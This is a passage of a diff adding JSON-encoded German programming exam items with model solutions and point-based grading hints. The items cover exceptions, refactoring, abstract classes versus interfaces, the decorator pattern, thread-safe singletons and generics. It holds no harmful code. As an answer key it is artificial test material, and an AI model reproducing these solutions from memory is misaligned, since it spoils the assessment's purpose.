+       "Begründen Sie, welche Art AuftragsFehler sein sollte."
+      ],
+      "punkte": 3,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "loesung": [
+       "AuftragsFehler sollte geprüft sein, weil fehlerhafte Kundendateien zu erwarten sind und der Aufrufer dem Kunden eine Meldung geben muss."
+      ],
+      "hinweise": [
+       {
+        "text": "geprüfte Ausnahme",
+        "punkte": 1
+       },
+       {
+        "text": "fehlerhafte Kundendateien sind zu erwarten, Aufrufer muss dem Kunden eine Meldung geben",
+        "punkte": 2
+       }
+      ]
+     },
+     {
+      "nr": "eb",
+      "operator": "nennen",
+      "text": [
+       "Nennen Sie zwei Fehler im Umgang mit Ausnahmen, die vermieden werden müssen."
+      ],
+      "punkte": 2,
+      "angaben": 2,
+      "antwort": {
+       "form": "angaben"
+      },
+      "loesung": [
+       "leere catch-Blöcke, die Fehler verschlucken",
+       "pauschales Fangen von Exception ohne Behandlung",
+       "Ausnahme ohne Ursache neu werfen (Stacktrace geht verloren)"
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u183",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 183,
+   "firma": "Kfz-Werkstatt Henning Bauer",
+   "ausgangssituation": [
+    "Die Kfz-Werkstatt Henning Bauer berechnet Reparaturen nach Arbeitswerten (AW). Die Methode in Anlage 1 wurde über Jahre ergänzt und soll nun für neue Fahrzeugarten überarbeitet werden.",
+    "Das Verhalten für bestehende Fahrzeugarten darf sich durch die Überarbeitung nicht ändern."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Bisherige Methode (Java)",
+     "zeilen": [
+      "double preis(String typ, int aw) {",
+      "  if (typ.equals(\"PKW\")) { double p = aw * 9.80; if (aw > 20) p = p * 0.95; return p; }",
+      "  if (typ.equals(\"TRANSPORTER\")) { double p = aw * 11.50; if (aw > 20) p = p * 0.95; return p; }",
+      "  if (typ.equals(\"MOTORRAD\")) { double p = aw * 8.40; if (aw > 20) p = p * 0.95; return p; }",
+      "  return 0;",
+      "}"
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Preisberechnung nach Arbeitswerten refaktorisieren",
+    "punkte": 28,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie drei Schwächen (Code Smells) der Methode mit ihrem jeweiligen Risiko."
+      ],
+      "punkte": 6,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 7
+      },
+      "loesung": [
+       "Duplizierter Code: Die Rabattregel steht dreimal, eine Änderung muss an allen Stellen gleich erfolgen.",
+       "Magische Zahlen: 20, 0.95 und die Sätze stehen ohne Namen im Code, ihre Bedeutung ist unklar.",
+       "Typ als Zeichenkette: Tippfehler wie Pkw fallen erst zur Laufzeit auf.",
+       "return 0 versteckt Fehler, ein falscher Typ führt zu einer kostenlosen Reparatur.",
+       "double für Geld führt zu Rundungsfehlern."
+      ],
+      "hinweise": [
+       {
+        "text": "erste Schwäche mit Risiko",
+        "punkte": 2
+       },
+       {
+        "text": "zweite Schwäche mit Risiko",
+        "punkte": 2
+       },
+       {
+        "text": "dritte Schwäche mit Risiko",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "erstellen",
+      "text": [
+       "Erstellen Sie den Code neu in Java mit einem Aufzählungstyp Fahrzeugtyp, benannten Konstanten und BigDecimal. Ein ungültiger Typ soll nicht mehr stillschweigend 0 liefern."
+      ],
+      "punkte": 10,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 16
+      },
+      "loesung": [
+       "public enum Fahrzeugtyp {",
+       "  PKW(\"9.80\"), TRANSPORTER(\"11.50\"), MOTORRAD(\"8.40\");",
+       "  final BigDecimal satzProAw;",
+       "  Fahrzeugtyp(String satz) { this.satzProAw = new BigDecimal(satz); }",
+       "}",
+       "private static final int RABATT_AB_AW = 20;",
+       "private static final BigDecimal RABATT_FAKTOR = new BigDecimal(\"0.95\");",
+       "BigDecimal preis(Fahrzeugtyp typ, int aw) {",
+       "  Objects.requireNonNull(typ);",
+       "  if (aw < 0) throw new IllegalArgumentException(\"AW negativ\");",
+       "  BigDecimal p = typ.satzProAw.multiply(BigDecimal.valueOf(aw));",
+       "  if (aw > RABATT_AB_AW) p = p.multiply(RABATT_FAKTOR);",
+       "  return p.setScale(2, RoundingMode.HALF_UP);",
+       "}",
+       "Ein Text aus der Oberfläche wird mit Fahrzeugtyp.valueOf umgewandelt, ein unbekannter Typ löst dort eine Ausnahme aus.",
+       "Neue Fahrzeugarten erfordern nur einen weiteren Eintrag im Aufzählungstyp."
+      ],
+      "hinweise": [
+       {
+        "text": "Aufzählungstyp mit Satz je Fahrzeugtyp",
+        "punkte": 3
+       },
+       {
+        "text": "benannte Konstanten für Rabattgrenze und Faktor",
+        "punkte": 2
+       },
+       {
+        "text": "Rechnung mit BigDecimal, Rabattregel nur einmal, Rundung auf 2 Stellen",
+        "punkte": 3
+       },
+       {
+        "text": "ungültige Eingaben lösen Ausnahme aus",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "ca",
+      "operator": "berechnen",
+      "text": [
+       "Berechnen Sie den Sollwert des Regressionstests PKW mit 20 AW (Grenze)."
+      ],
+      "punkte": 2,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "€",
+       "ergebnis": 196.0,
+       "toleranz": 0.001,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "PKW, 20 AW: 20 · 9,80 € = 196,00 € (Grenze, noch kein Rabatt)"
+      ],
+      "hinweise": [
+       {
+        "text": "20 · 9,80 €, noch kein Rabatt",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "cb",
+      "operator": "berechnen",
+      "text": [
+       "Berechnen Sie den Sollwert für PKW mit 21 AW."
+      ],
+      "punkte": 3,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "€",
+       "ergebnis": 195.51,
+       "toleranz": 0.001,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "PKW, 21 AW: 21 · 9,80 € = 205,80 €, · 0,95 = 195,51 €"
+      ],
+      "hinweise": [
+       {
+        "text": "21 · 9,80 € = 205,80 €",
+        "punkte": 1
+       },
+       {
+        "text": "Rabatt 0,95 angewendet",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "cc",
+      "operator": "berechnen",
+      "text": [
+       "Berechnen Sie den Sollwert für TRANSPORTER mit 30 AW."
+      ],
+      "punkte": 3,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "€",
+       "ergebnis": 327.75,
+       "toleranz": 0.001,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "TRANSPORTER, 30 AW: 30 · 11,50 € = 345,00 €, · 0,95 = 327,75 €"
+      ],
+      "hinweise": [
+       {
+        "text": "30 · 11,50 € = 345,00 €",
+        "punkte": 1
+       },
+       {
+        "text": "Rabatt 0,95 angewendet",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "cd",
+      "operator": "berechnen",
+      "text": [
+       "Berechnen Sie den Sollwert für MOTORRAD mit 10 AW."
+      ],
+      "punkte": 2,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "€",
+       "ergebnis": 84.0,
+       "toleranz": 0.001,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "MOTORRAD, 10 AW: 10 · 8,40 € = 84,00 €"
+      ],
+      "hinweise": [
+       {
+        "text": "10 · 8,40 €",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie, wie diese Regressionstests bei der Überarbeitung eingesetzt werden."
+      ],
+      "punkte": 2,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 3
+      },
+      "loesung": [
+       "Die Tests laufen vor und nach der Änderung und müssen dieselben Ergebnisse liefern."
+      ],
+      "hinweise": [
+       {
+        "text": "Tests laufen vor und nach der Änderung",
+        "punkte": 1
+       },
+       {
+        "text": "müssen dieselben Ergebnisse liefern, sonst hat sich das Verhalten geändert",
+        "punkte": 1
+       }
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u184",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 184,
+   "firma": "Autoteiler Musterstadt",
+   "ausgangssituation": [
+    "Der Carsharing-Verein Autoteiler Musterstadt verleiht Fahrzeuge an seine Mitglieder. Eine Fahrt kostet eine Grundgebühr von 1,50 €, dazu einen Preis je Kilometer und 0,10 € je Minute. Der Kilometerpreis hängt vom Fahrzeug ab: Kleinwagen 0,29 € je km, Transporter 0,45 € je km, Elektroauto 0,22 € je km.",
+    "Elektroautos melden zusätzlich ihren Ladestand in Prozent. Künftig sollen auch Lastenräder mit Akku angeboten werden, die kein Kraftfahrzeug sind, aber ebenfalls einen Ladestand melden."
+   ],
+   "aufgabe": {
+    "titel": "Carsharing-Flotte mit abstrakter Klasse und Interface",
+    "punkte": 28,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie die Unterschiede zwischen einer abstrakten Klasse und einem Interface."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 5
+      },
+      "loesung": [
+       "Eine abstrakte Klasse kann Attribute, Konstruktoren und fertige Methoden enthalten, eine Klasse erbt nur von einer Oberklasse.",
+       "Ein Interface beschreibt einen Vertrag aus Methoden ohne Zustand, eine Klasse kann mehrere Interfaces implementieren."
+      ],
+      "hinweise": [
+       {
+        "text": "abstrakte Klasse: Attribute, Konstruktoren, fertige Methoden; nur eine Oberklasse",
+        "punkte": 2
+       },
+       {
+        "text": "Interface: Vertrag aus Methoden ohne Zustand; mehrere Interfaces je Klasse",
+        "punkte": 2
+       }
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "begruenden",
+      "text": [
+       "Begründen Sie, wofür Sie in diesem Fall eine abstrakte Klasse und wofür ein Interface verwenden."
+      ],
+      "punkte": 6,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 7
+      },
+      "loesung": [
+       "Fahrzeug wird abstrakte Klasse, weil Kennzeichen und die Preisformel für alle Fahrzeuge gleich sind.",
+       "Akkubetrieben wird ein Interface, weil auch Lastenräder ohne Bezug zu Fahrzeug einen Ladestand melden."
+      ],
+      "hinweise": [
+       {
+        "text": "Fahrzeug abstrakte Klasse: Kennzeichen und Preisformel für alle gleich",
+        "punkte": 3
+       },
+       {
+        "text": "Akkubetrieben als Interface: auch Lastenräder ohne Bezug zu Fahrzeug melden einen Ladestand",
+        "punkte": 3
+       }
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "erstellen",
+      "text": [
+       "Erstellen Sie die Klassen Fahrzeug, Kleinwagen, Transporter, Elektroauto, Lastenrad und das Interface Akkubetrieben in UML-Text-Notation."
+      ],
+      "punkte": 5,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 10
+      },
+      "loesung": [
+       "abstract Fahrzeug",
+       "- kennzeichen: String",
+       "+ Fahrzeug(kennzeichen: String)",
+       "+ fahrtpreis(km: int, minuten: int): BigDecimal",
+       "# kmPreis(): BigDecimal {abstract}",
+       "Kleinwagen, Transporter erben von Fahrzeug",
+       "Elektroauto erbt von Fahrzeug und implementiert Akkubetrieben",
+       "Lastenrad implementiert Akkubetrieben",
+       "interface Akkubetrieben",
+       "+ ladestandProzent(): int"
+      ],
+      "hinweise": [
+       {
+        "text": "abstrakte Klasse Fahrzeug mit kennzeichen, fahrtpreis und abstraktem kmPreis",
+        "punkte": 2
+       },
+       {
+        "text": "Vererbung der drei Fahrzeugarten",
+        "punkte": 1
+       },
+       {
+        "text": "Interface Akkubetrieben mit ladestandProzent, umgesetzt von Elektroauto und Lastenrad",
+        "punkte": 2
+       }
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "erstellen",
+      "text": [
+       "Erstellen Sie in Java die abstrakte Klasse Fahrzeug mit der Methode fahrtpreis(km, minuten) sowie die Klasse Elektroauto."
+      ],
+      "punkte": 7,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 18
+      },
+      "loesung": [
+       "public abstract class Fahrzeug {",
+       "  private static final BigDecimal GRUND = new BigDecimal(\"1.50\");",
+       "  private static final BigDecimal JE_MINUTE = new BigDecimal(\"0.10\");",
+       "  private final String kennzeichen;",
+       "  protected Fahrzeug(String kennzeichen) { this.kennzeichen = kennzeichen; }",
+       "  protected abstract BigDecimal kmPreis();",
+       "  public BigDecimal fahrtpreis(int km, int minuten) {",
+       "    return GRUND.add(kmPreis().multiply(BigDecimal.valueOf(km)))",
+       "      .add(JE_MINUTE.multiply(BigDecimal.valueOf(minuten)));",
+       "  }",
+       "}",
+       "public class Elektroauto extends Fahrzeug implements Akkubetrieben {",
+       "  private int ladestand;",
+       "  public Elektroauto(String kz, int ladestand) { super(kz); this.ladestand = ladestand; }",
+       "  @Override protected BigDecimal kmPreis() { return new BigDecimal(\"0.22\"); }",
+       "  @Override public int ladestandProzent() { return ladestand; }",
+       "}",
+       "Die Formel steht einmal in Fahrzeug (Schablonenmethode), Unterklassen liefern nur den Kilometerpreis."
+      ],
+      "hinweise": [
+       {
+        "text": "Konstanten Grundgebühr und Minutenpreis, abstrakte Methode kmPreis()",
+        "punkte": 2
+       },
+       {
+        "text": "fahrtpreis: Grundgebühr + km · kmPreis + Minuten · 0,10",
+        "punkte": 2
+       },
+       {
+        "text": "Elektroauto erbt und implementiert Akkubetrieben, liefert 0,22 und Ladestand",
+        "punkte": 3
+       }
+      ]
+     },
+     {
+      "nr": "ea",
+      "operator": "berechnen",
+      "text": [
+       "Berechnen Sie den Preis einer Fahrt mit dem Kleinwagen über 34 km in 50 Minuten."
+      ],
+      "punkte": 2,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "€",
+       "ergebnis": 16.36,
+       "toleranz": 0.001,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "1,50 € + 34 · 0,29 € + 50 · 0,10 € = 1,50 € + 9,86 € + 5,00 € = 16,36 €"
+      ],
+      "hinweise": [
+       {
+        "text": "1,50 € + 9,86 € + 5,00 €",
+        "punkte": 1
+       }
+      ]
+     },
+     {
+      "nr": "eb",
+      "operator": "berechnen",
+      "text": [
+       "Berechnen Sie den Preis derselben Fahrt mit dem Elektroauto."
+      ],
+      "punkte": 2,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "€",
+       "ergebnis": 13.98,
+       "toleranz": 0.001,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "1,50 € + 34 · 0,22 € + 50 · 0,10 € = 1,50 € + 7,48 € + 5,00 € = 13,98 €"
+      ],
+      "hinweise": [
+       {
+        "text": "1,50 € + 7,48 € + 5,00 €",
+        "punkte": 1
+       }
+      ]
+     },
+     {
+      "nr": "ec",
+      "operator": "berechnen",
+      "text": [
+       "Berechnen Sie den Preis einer Fahrt mit dem Transporter über 12 km in 95 Minuten."
+      ],
+      "punkte": 2,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "€",
+       "ergebnis": 16.4,
+       "toleranz": 0.001,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "1,50 € + 12 · 0,45 € + 95 · 0,10 € = 1,50 € + 5,40 € + 9,50 € = 16,40 €"
+      ],
+      "hinweise": [
+       {
+        "text": "1,50 € + 5,40 € + 9,50 €",
+        "punkte": 1
+       }
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u185",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 185,
+   "firma": "Pizzeria Lucio Ferrante",
+   "ausgangssituation": [
+    "Die Pizzeria Lucio Ferrante baut eine Bestell-App. Jede Pizza kann mit beliebig vielen Extras ergänzt werden, ein Extra darf auch mehrfach vorkommen. Grundpreise: Margherita 7,50 €, Funghi 8,90 €. Aufschläge: Extra Käse 1,20 €, Schinken 1,80 €, scharf 0,50 €.",
+    "Ein erster Entwurf sah Unterklassen wie MargheritaMitKaese, MargheritaMitKaeseUndSchinken usw. vor. Das Interface steht in Anlage 1."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Interface IGericht (C#)",
+     "zeilen": [
+      "public interface IGericht {",
+      "  decimal Preis();",
+      "  string Beschreibung();",
+      "}"
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Pizzabestellung mit Extras über das Dekorierermuster",
+    "punkte": 21,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie, warum der Entwurf mit Unterklassen nicht tragfähig ist."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 5
+      },
+      "loesung": [
+       "Jede Kombination braucht eine eigene Klasse, die Zahl wächst exponentiell mit den Extras (Klassenexplosion).",
+       "Mehrfache Extras und neue Extras lassen sich nur mit noch mehr Klassen abbilden.",
+       "Der Dekorierer setzt Komposition statt Vererbung ein und kombiniert Extras zur Laufzeit."
+      ],
+      "hinweise": [
+       {
+        "text": "jede Kombination eigene Klasse, Zahl wächst exponentiell (Klassenexplosion)",
+        "punkte": 2
+       },
+       {
+        "text": "mehrfache und neue Extras nur mit noch mehr Klassen",
+        "punkte": 1
+       },
+       {
+        "text": "Dekorierer: Komposition statt Vererbung, Kombination zur Laufzeit",
+        "punkte": 1
+       }
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "berechnen",
+      "text": [
+       "Berechnen Sie, wie viele Klassen einschließlich der beiden Grundpizzen für zwei Pizzen und drei Extras nötig wären, wenn jedes Extra höchstens einmal vorkommt."
+      ],
+      "punkte": 3,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "Klassen",
+       "ergebnis": 16,
+       "toleranz": 0,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "Je Pizza gibt es 2 hoch 3 = 8 Kombinationen aus drei Extras, für zwei Pizzen also 2 · 8 = 16 Klassen einschließlich der beiden Grundpizzen ohne Extra.",
+       "Ohne die beiden Grundpizzen wären es 2 · 7 = 14 zusätzliche Unterklassen."
+      ],
+      "hinweise": [
+       {
+        "text": "je Pizza 2 hoch 3 = 8 Kombinationen",
+        "punkte": 1
+       },
+       {
+        "text": "für zwei Pizzen 2 · 8",
+        "punkte": 1
+       }
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "erstellen",
+      "text": [
+       "Erstellen Sie das Dekorierermuster in C#: die Klasse Margherita, eine abstrakte Klasse ExtraDekorierer und die Dekorierer Kaese, Schinken und Scharf."
+      ],
+      "punkte": 10,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 20
+      },
+      "loesung": [
+       "public class Margherita : IGericht {",
+       "  public decimal Preis() => 7.50m;",
+       "  public string Beschreibung() => \"Margherita\";",
+       "}",
+       "public abstract class ExtraDekorierer : IGericht {",
+       "  protected readonly IGericht innen;",
+       "  protected ExtraDekorierer(IGericht innen) { this.innen = innen; }",
+       "  public abstract decimal Preis();",
+       "  public abstract string Beschreibung();",
+       "}",
+       "public class Kaese : ExtraDekorierer {",
+       "  public Kaese(IGericht innen) : base(innen) { }",
+       "  public override decimal Preis() => innen.Preis() + 1.20m;",
+       "  public override string Beschreibung() => innen.Beschreibung() + \", Käse\";",
+       "}",
+       "Schinken (+ 1.80m, \", Schinken\") und Scharf (+ 0.50m, \", scharf\") sind genauso aufgebaut.",
+       "Jeder Dekorierer implementiert selbst IGericht und kann deshalb wieder verpackt werden."
+      ],
+      "hinweise": [
+       {
+        "text": "Margherita implementiert IGericht mit 7,50 €",
+        "punkte": 2
+       },
+       {
+        "text": "ExtraDekorierer implementiert IGericht und hält das innere Gericht",
+        "punkte": 3
+       },
+       {
+        "text": "Dekorierer addieren ihren Aufschlag zum inneren Preis",
+        "punkte": 3
+       },
+       {
+        "text": "Dekorierer hängen ihren Text an die innere Beschreibung",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "da",
+      "operator": "ermitteln",
+      "text": [
+       "Ermitteln Sie die Beschreibung für new Scharf(new Schinken(new Kaese(new Kaese(new Margherita()))))."
+      ],
+      "punkte": 2,
+      "antwort": {
+       "form": "luecke",
+       "felder": [
+        {
+         "name": "Beschreibung",
+         "art": "text",
+         "loesung": [
+          "Margherita, Käse, Käse, Schinken, scharf"
+         ],
+         "punkte": 2
+        }
+       ]
+      },
+      "loesung": [
+       "Beschreibung: Margherita, Käse, Käse, Schinken, scharf",
+       "Die Aufrufe laufen von außen nach innen, die Texte werden von innen nach außen angehängt."
+      ]
+     },
+     {
+      "nr": "db",
+      "operator": "berechnen",
+      "text": [
+       "Berechnen Sie den Preis dieses Gerichts."
+      ],
+      "punkte": 2,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "€",
+       "ergebnis": 12.2,
+       "toleranz": 0.001,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "7,50 € + 1,20 € + 1,20 € + 1,80 € + 0,50 € = 12,20 €"
+      ],
+      "hinweise": [
+       {
+        "text": "Grundpreis und alle vier Aufschläge addiert",
+        "punkte": 1
+       }
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u186",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 186,
+   "firma": "Privatbrauerei Kellerhoff",
+   "ausgangssituation": [
+    "Die Privatbrauerei Kellerhoff steuert Sudkessel und Gärtanks mit einer Java-Anwendung. Alle Module lesen Einstellungen aus einer gemeinsamen Konfiguration. Ein Entwickler hat sie wie in Anlage 1 umgesetzt.",
+    "Künftig greifen die Tank-Überwachung und die Rezeptverwaltung in eigenen Threads gleichzeitig zu."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Klasse Konfig und Testcode (Java)",
+     "zeilen": [
+      "public class Konfig {",
+      "  private static Konfig instanz;",
+      "  static int erzeugt = 0;",
+      "  private final Map<String, String> werte = new HashMap<>();",
+      "  private Konfig() { erzeugt++; werte.put(\"sud\", \"Hell\"); }",
+      "  public static Konfig get() {",
+      "    if (instanz == null) instanz = new Konfig();",
+      "    return instanz;",
+      "  }",
+      "  public void setze(String k, String v) { werte.put(k, v); }",
+      "  public String wert(String k) { return werte.get(k); }",
+      "}",
+      "",
+      "// Testcode",
+      "Konfig a = Konfig.get();",
+      "Konfig b = Konfig.get();",
+      "a.setze(\"sud\", \"Dunkel\");",
+      "System.out.println(b.wert(\"sud\") + \" \" + (a == b) + \" \" + Konfig.erzeugt);"
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Gemeinsame Konfiguration einer Brauerei-Steuerung",
+    "punkte": 25,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "ermitteln",
+      "text": [
+       "Ermitteln Sie die Ausgabe des Testcodes."
+      ],
+      "punkte": 3,
+      "antwort": {
+       "form": "luecke",
+       "felder": [
+        {
+         "name": "b.wert(\"sud\")",
+         "art": "text",
+         "loesung": [
+          "Dunkel"
+         ],
+         "punkte": 1
+        },
+        {
+         "name": "a == b",
+         "art": "text",
+         "loesung": [
+          "true"
+         ],
+         "punkte": 1
+        },
+        {
+         "name": "Konfig.erzeugt",
+         "art": "zahl",
+         "loesung": [
+          "1"
+         ],
+         "punkte": 1
+        }
+       ]
+      },
+      "loesung": [
+       "Ausgabe: Dunkel true 1",
+       "a und b zeigen auf dasselbe Objekt, die Änderung über a ist über b sichtbar.",
+       "a == b ist true, der Konstruktor lief nur einmal, deshalb ist erzeugt 1."
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie die drei Merkmale, die Konfig zu einem Singleton machen."
+      ],
+      "punkte": 6,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 7
+      },
+      "loesung": [
+       "privater Konstruktor, damit kein anderer Code new Konfig() aufrufen kann,",
+       "privates statisches Attribut, das die einzige Instanz hält,",
+       "öffentliche statische Zugriffsmethode get(), die immer diese Instanz liefert."
+      ],
+      "hinweise": [
+       {
+        "text": "privater Konstruktor, kein new Konfig() von außen",
+        "punkte": 2
+       },
+       {
+        "text": "privates statisches Attribut hält die einzige Instanz",
+        "punkte": 2
+       },
+       {
+        "text": "öffentliche statische Methode get() liefert immer diese Instanz",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie, warum get() bei mehreren Threads mehr als ein Objekt erzeugen kann."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 5
+      },
+      "loesung": [
+       "Zwei Threads können gleichzeitig instanz == null prüfen, beide sehen null und erzeugen je ein Objekt.",
+       "Ein Thread arbeitet dann mit einer anderen Konfiguration als der zweite, Änderungen gehen verloren."
+      ],
+      "hinweise": [
+       {
+        "text": "zwei Threads prüfen gleichzeitig instanz == null, beide erzeugen ein Objekt",
+        "punkte": 2
+       },
+       {
+        "text": "Threads arbeiten mit verschiedenen Konfigurationen, Änderungen gehen verloren",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "erstellen",
+      "text": [
+       "Erstellen Sie eine threadsichere Variante von Konfig."
+      ],
+      "punkte": 5,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 8
+      },
+      "loesung": [
+       "public class Konfig {",
+       "  private Konfig() { werte.put(\"sud\", \"Hell\"); }",
+       "  private static class Halter { static final Konfig INSTANZ = new Konfig(); }",
+       "  public static Konfig get() { return Halter.INSTANZ; }",
+       "  private final Map<String, String> werte = new ConcurrentHashMap<>();",
+       "}",
+       "Die JVM initialisiert die Holder-Klasse genau einmal und threadsicher beim ersten Zugriff.",
+       "Die Map wird zusätzlich als ConcurrentHashMap geführt, weil mehrere Threads gleichzeitig lesen und schreiben."
+      ],
+      "hinweise": [
+       {
+        "text": "threadsichere Erzeugung (Holder-Klasse, synchronized oder Enum)",
+        "punkte": 3
+       },
+       {
+        "text": "Map threadsicher (ConcurrentHashMap)",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "e",
+      "operator": "begruenden",
+      "text": [
+       "Begründen Sie, warum das Singleton Unit-Tests erschwert."
+      ],
+      "punkte": 3,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "loesung": [
+       "Das Singleton ist globaler Zustand, Tests beeinflussen sich gegenseitig, wenn einer einen Wert ändert.",
+       "Klassen, die Konfig.get() direkt aufrufen, lassen sich nicht mit einer Testkonfiguration prüfen."
+      ],
+      "hinweise": [
+       {
+        "text": "globaler Zustand: Tests beeinflussen sich gegenseitig",
+        "punkte": 1
+       },
+       {
+        "text": "direkter Aufruf von Konfig.get() verhindert eine Testkonfiguration",
+        "punkte": 2
+       }
+      ]
+     },
+     {
+      "nr": "f",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie eine Alternative mit Dependency Injection."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 5
+      },
+      "loesung": [
+       "Bei Dependency Injection erhält jedes Modul die Konfiguration über den Konstruktor, zum Beispiel new Sudsteuerung(konfig).",
+       "Das Programm erzeugt genau ein Objekt und reicht es weiter, im Test wird ein eigenes Objekt mit Testwerten übergeben."
+      ],
+      "hinweise": [
+       {
+        "text": "Modul erhält die Konfiguration über den Konstruktor (new Sudsteuerung(konfig))",
+        "punkte": 2
+       },
+       {
+        "text": "Programm erzeugt ein Objekt und reicht es weiter, Test übergibt eigenes",
+        "punkte": 2
+       }
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u187",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 187,
+   "firma": "Baumarkt Lenz",
+   "ausgangssituation": [
+    "Der Baumarkt Lenz verwaltet Kleinteile in Fächern. Der bisherige Java-Code nutzt Listen ohne Typangabe (Anlage 1).",
+    "Neu soll eine generische Klasse Fach entstehen, die nur Artikel eines Typs aufnimmt, höchstens eine feste Anzahl speichert und den ältesten Artikel zuerst herausgibt. Zusätzlich wird die Hilfsmethode groesstes gebraucht (Anlage 2)."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Bisheriger Code (Java)",
+     "zeilen": [
+      "List fach = new ArrayList();",
+      "fach.add(\"Schraube M6\");",
+      "fach.add(42);",
+      "for (Object o : fach) {",
+      "  String s = (String) o;",
+      "  System.out.println(s.toUpperCase());",
+      "}"
+     ]
+    },
+    {
+     "nr": "2",
+     "art": "code",
+     "titel": "Hilfsmethode groesstes (Java)",
+     "zeilen": [
+      "static <T extends Comparable<T>> T groesstes(List<T> liste) {",
+      "  T max = liste.get(0);",
